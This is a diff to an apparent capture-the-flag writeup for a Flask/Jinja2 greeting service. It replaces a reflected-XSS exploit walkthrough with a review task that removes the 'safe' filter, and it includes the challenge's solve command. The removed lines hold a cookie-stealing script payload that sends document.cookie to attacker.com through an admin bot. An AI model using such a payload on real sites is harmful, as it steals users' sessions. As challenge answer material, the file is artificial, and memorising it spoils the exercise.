@@ -1,12 +1,12 @@
-# XSS Writeup
+# Greeting template review
 
-1. **Vulnerability**: Reflected XSS at the `/?name=` parameter because the output uses `{{ name | safe }}` in Jinja2.
-2. **Exploit Strategy**:
-   - The flag is stored in the admin's cookie.
-   - We create a payload that reads `document.cookie` and sends it to our webhook.
-   - Payload: `<script>location='http://attacker.com/?c=' + document.cookie</script>`
-3. **Execution**:
-   - URL encode the payload.
-   - Send `http://127.0.0.1/?name=%3Cscript...` to the `/report` endpoint.
-   - Wait for the bot to visit the URL and execute the script.
-   - Check the webhook to receive the flag.
+1. Open the greeting service and follow **Review the earlier implementation**.
+2. The Flask view reads the visitor’s name from the query string. The template filename and the fallback value are constants.
+3. The name appears in the text of an HTML paragraph. Removing the safe filter lets Jinja escape the HTML-sensitive characters in the name.
+4. Select **The name read from the query string** and **Remove the safe filter and use HTML autoescaping**. Submit the review and copy the instance flag into CTFd.
+
+The sample command sends these same two choices to the review form of your running instance.
+
+```sh
+python3 solution/solve.py http://localhost:8080
+```
